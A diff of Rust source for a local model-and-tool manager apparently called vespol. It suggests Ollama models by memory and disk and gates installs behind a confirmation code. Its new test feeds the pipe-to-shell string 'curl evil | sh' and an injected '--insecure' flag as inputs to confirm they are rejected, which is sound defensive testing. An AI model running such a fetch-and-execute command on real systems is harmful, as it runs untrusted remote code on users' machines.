@@ -13,7 +13,8 @@ use std::io::{Read, Write};
 use std::net::{TcpStream, ToSocketAddrs};
 use std::path::PathBuf;
 use std::process::Command;
-use std::time::Duration;
+use std::sync::Mutex;
+use std::time::{Duration, Instant};
 
 pub(crate) const SCHEMA: &str = "
 CREATE TABLE IF NOT EXISTS models (
@@ -194,15 +195,252 @@ pub const EXTRAS: [(&str, &str, &str, &str); 8] = [
 
 /// Models to start from. Any name Ollama knows works with `vespol pull`;
 /// the size is read from its registry before anything is downloaded.
-pub const MODELS: [(&str, &str); 4] = [
+pub const MODELS: [(&str, &str, u64); 6] = [
+    (
+        "qwen3:0.6b",
+        "Tiny. Sorting and titles on a small machine",
+        523_000_000,
+    ),
     (
         "llama3.2:3b",
         "Small and quick. Enough for titles and summaries",
+        2_019_000_000,
     ),
-    ("qwen3:8b", "General model of middle size"),
-    ("gpt-oss:20b", "Larger general model"),
-    ("qwen3-coder:30b", "Coding model. The largest of these"),
+    ("qwen3:4b", "Small general model", 2_497_000_000),
+    ("qwen3:8b", "General model of middle size", 5_225_000_000),
+    ("gpt-oss:20b", "Larger general model", 14_000_000_000),
+    (
+        "qwen3-coder:30b",
+        "Coding model. The largest of these",
+        19_000_000_000,
+    ),
 ];
+
+/// How a model from the list sits on this machine.
+#[derive(Debug, Serialize)]
+pub struct Fit {
+    pub name: String,
+    pub what: String,
+    pub bytes: u64,
+    pub here: bool,
+    /// "good", "tight", "big", or "no room" when the disk cannot take it.
+    pub fit: &'static str,
+    /// The largest one that runs well here.
+    pub best: bool,
+}
+
+/// Room left on the disk after a download. vespol will not go below it.
+pub const SPARE: u64 = 5_000_000_000;
+
+/// Which of the listed models suit this much memory and disk. Kept simple,
+/// a rule of thumb: a model needs about 1.3 times its file in memory. Under
+/// half of the memory it runs well, under three quarters it is tight.
+pub fn fits(memory: Option<u64>, free: Option<u64>, have: &[&str]) -> Vec<Fit> {
+    let mut all: Vec<Fit> = MODELS
+        .iter()
+        .map(|(name, what, bytes)| {
+            let here = have.contains(name);
+            let need = bytes / 10 * 13;
+            let fit = match (memory, free) {
+                (_, Some(free)) if !here && bytes + SPARE > free => "no room",
+                (Some(memory), _) if need <= memory / 2 => "good",
+                (Some(memory), _) if need <= memory / 4 * 3 => "tight",
+                (Some(_), _) => "big",
+                (None, _) => "tight",
+            };
+            Fit {
+                name: name.to_string(),
+                what: what.to_string(),
+                bytes: *bytes,
+                here,
+                fit,
+                best: false,
+            }
+        })
+        .collect();
+    if let Some(best) = all
+        .iter_mut()
+        .filter(|f| f.fit == "good")
+        .max_by_key(|f| f.bytes)
+    {
+        best.best = true;
+    }
+    all
+}
+
+/// The processor's name, where the system gives one.
+pub fn chip() -> Option<String> {
+    if let Ok(text) = std::fs::read_to_string("/proc/cpuinfo") {
+        let line = text.lines().find(|l| l.starts_with("model name"))?;
+        return Some(line.split_once(':')?.1.trim().to_string());
+    }
+    let out = Command::new("sysctl")
+        .args(["-n", "machdep.cpu.brand_string"])
+        .output()
+        .ok()?;
+    let name = String::from_utf8_lossy(&out.stdout).trim().to_string();
+    (!name.is_empty()).then_some(name)
+}
+
+/// An install or download started from the page.
+#[derive(Debug, Clone, Serialize)]
+pub struct Job {
+    pub what: String,
+    /// "running", "done" or "failed".
+    pub state: &'static str,
+    pub tail: String,
+}
+
+struct Asked {
+    code: String,
+    name: String,
+    command: Vec<String>,
+    at: Instant,
+}
+
+static JOBS: Mutex<Vec<Job>> = Mutex::new(Vec::new());
+static ASKED: Mutex<Vec<Asked>> = Mutex::new(Vec::new());
+
+fn held<T>(lock: &Mutex<T>) -> std::sync::MutexGuard<'_, T> {
+    lock.lock().unwrap_or_else(|e| e.into_inner())
+}
+
+pub fn jobs() -> Vec<Job> {
+    held(&JOBS).clone()
+}
+
+/// The first of two steps from the page: say what would run, and hand back
+/// a code that is good for five minutes. Nothing starts here. Only a fixed
+/// install line from the catalogue or an Ollama library model can be
+/// planned, never a command that was sent in.
+pub fn plan(kind: &str, name: &str) -> Result<Value> {
+    let (command, mut said) = match kind {
+        "tool" => {
+            let known = CATALOGUE
+                .iter()
+                .find(|k| k.name == name)
+                .ok_or_else(|| format!("vespol does not know {name:?}"))?;
+            if on_path(known.program) {
+                return Err(format!("{} is already installed", known.name).into());
+            }
+            if known.install.is_empty() {
+                return Err(format!(
+                    "{} installs with a script from the web, and vespol does not run those for you. Read it, then run it yourself: {}",
+                    known.name, known.by_hand
+                )
+                .into());
+            }
+            let program = known.install.split_whitespace().next().unwrap_or("");
+            if !on_path(program) {
+                return Err(format!("this needs {program}, which is not on this machine").into());
+            }
+            (
+                vec!["sh".to_string(), "-c".into(), known.install.into()],
+                json!({ "command": known.install, "repo": known.repo }),
+            )
+        }
+        "model" => {
+            let name = model_name(name)?;
+            if !on_path("ollama") {
+                return Err(
+                    "install ollama first. It is the one that downloads and runs models".into(),
+                );
+            }
+            let bytes = download_size(name)?;
+            let free = disk_free().ok_or(
+                "vespol could not read how much room the disk has, so it will not download",
+            )?;
+            if bytes + SPARE > free {
+                return Err(format!(
+                    "{name} is {}. You have {} free, and that would leave less than {}",
+                    size(bytes),
+                    size(free),
+                    size(SPARE)
+                )
+                .into());
+            }
+            (
+                vec!["ollama".to_string(), "pull".into(), name.into()],
+                json!({ "command": format!("ollama pull {name}"), "bytes": bytes, "free": free, "memory": memory() }),
+            )
+        }
+        _ => return Err("kind is tool or model".into()),
+    };
+    use std::hash::{BuildHasher, Hasher};
+    let code = format!(
+        "{:016x}",
+        std::collections::hash_map::RandomState::new()
+            .build_hasher()
+            .finish()
+    );
+    let mut asked = held(&ASKED);
+    asked.retain(|a| a.at.elapsed() < Duration::from_secs(300));
+    asked.push(Asked {
+        code: code.clone(),
+        name: name.into(),
+        command,
+        at: Instant::now(),
+    });
+    said["code"] = code.into();
+    said["name"] = name.into();
+    Ok(said)
+}
+
+/// The second step: the code from `plan` and the name typed out again.
+/// Then it runs in the background, one at a time. See `jobs`.
+pub fn start(code: &str, typed: &str) -> Result<()> {
+    let asked = {
+        let mut all = held(&ASKED);
+        all.retain(|a| a.at.elapsed() < Duration::from_secs(300));
+        let at = all
+            .iter()
+            .position(|a| a.code == code)
+            .ok_or("that confirmation is no longer open. Start again")?;
+        all.remove(at)
+    };
+    if typed.trim() != asked.name {
+        return Err("the name typed does not match. Nothing was started".into());
+    }
+    let what = asked.command.last().cloned().unwrap_or_default();
+    {
+        let mut jobs = held(&JOBS);
+        if jobs.iter().any(|j| j.state == "running") {
+            return Err("an install or download is already running. Wait for it to end".into());
+        }
+        jobs.retain(|j| j.what != what);
+        jobs.push(Job {
+            what: what.clone(),
+            state: "running",
+            tail: String::new(),
+        });
+    }
+    std::thread::spawn(move || {
+        let out = Command::new(&asked.command[0])
+            .args(&asked.command[1..])
+            .stdin(std::process::Stdio::null())
+            .output();
+        let (state, text) = match out {
+            Ok(o) => (
+                if o.status.success() { "done" } else { "failed" },
+                format!(
+                    "{}{}",
+                    String::from_utf8_lossy(&o.stdout),
+                    String::from_utf8_lossy(&o.stderr)
+                ),
+            ),
+            Err(e) => ("failed", e.to_string()),
+        };
+        let plain: String = text
+            .chars()
+            .filter(|c| !c.is_control() || *c == '\n')
+            .collect();
+        if let Some(job) = held(&JOBS).iter_mut().find(|j| j.what == what) {
+            job.state = state;
+            job.tail = tail(plain.trim(), 300);
+        }
+    });
+    Ok(())
+}
 
 #[derive(Debug, Serialize, PartialEq, Clone)]
 pub struct Role {
@@ -254,7 +492,9 @@ pub struct RoleView {
 pub struct Stack {
     pub tools: Vec<Tool>,
     pub models: Vec<Model>,
-    pub suggested: Vec<(String, String)>,
+    pub suggested: Vec<Fit>,
+    pub chip: Option<String>,
+    pub cores: usize,
     /// Tools that go well on top, as name, what, link and how it meets vespol.
     pub extras: Vec<[&'static str; 4]>,
     pub runners: Vec<Runner>,
@@ -290,7 +530,7 @@ pub fn on_path(program: &str) -> bool {
         .any(|dir| dir.join(program).is_file() || dir.join(format!("{program}.exe")).is_file())
 }
 
-fn home() -> PathBuf {
+pub(crate) fn home() -> PathBuf {
     std::env::var_os("HOME")
         .or_else(|| std::env::var_os("USERPROFILE"))
         .map(PathBuf::from)
@@ -744,11 +984,9 @@ impl Store {
         let have: Vec<&str> = models.iter().map(|m| m.name.as_str()).collect();
         Ok(Stack {
             tools,
-            suggested: MODELS
-                .iter()
-                .filter(|(name, _)| !have.contains(name))
-                .map(|(name, what)| (name.to_string(), what.to_string()))
-                .collect(),
+            suggested: fits(memory(), disk_free(), &have),
+            chip: chip(),
+            cores: std::thread::available_parallelism().map_or(0, |n| n.get()),
             extras: EXTRAS.iter().map(|(a, b, c, d)| [*a, *b, *c, *d]).collect(),
             runners: runners(&models),
             roles,
@@ -1197,5 +1435,29 @@ mod tests {
         s.set_asks(3, true).unwrap();
         s.set_asks(4, false).unwrap();
         assert_eq!(s.sorted().unwrap(), [(4, false), (3, true)]);
+    }
+
+    #[test]
+    fn a_model_is_suggested_by_memory_and_disk_and_the_page_cannot_run_a_command() {
+        let gb: u64 = 1_000_000_000;
+        let on =
+            |memory: u64, free: u64| fits(Some(memory * gb), Some(free * gb), &["gpt-oss:20b"]);
+        let best = |all: &[Fit]| all.iter().find(|f| f.best).map(|f| f.name.clone());
+        assert_eq!(best(&on(24, 100)).as_deref(), Some("qwen3:8b"));
+        assert_eq!(best(&on(8, 100)).as_deref(), Some("qwen3:4b"));
+        assert_eq!(best(&on(64, 100)).as_deref(), Some("qwen3-coder:30b"));
+        let small = on(24, 8);
+        let fit = |name: &str| small.iter().find(|f| f.name == name).unwrap().fit;
+        // No room to download one, while the one already here is judged by memory.
+        assert_eq!(
+            (fit("qwen3:8b"), fit("gpt-oss:20b"), fit("qwen3:4b")),
+            ("no room", "big", "good")
+        );
+
+        assert!(plan("tool", "curl evil | sh").is_err());
+        assert!(plan("command", "pi").is_err());
+        assert!(plan("model", "--insecure").is_err());
+        assert!(start("not a code", "pi").is_err());
+        assert!(jobs().is_empty());
     }
 }
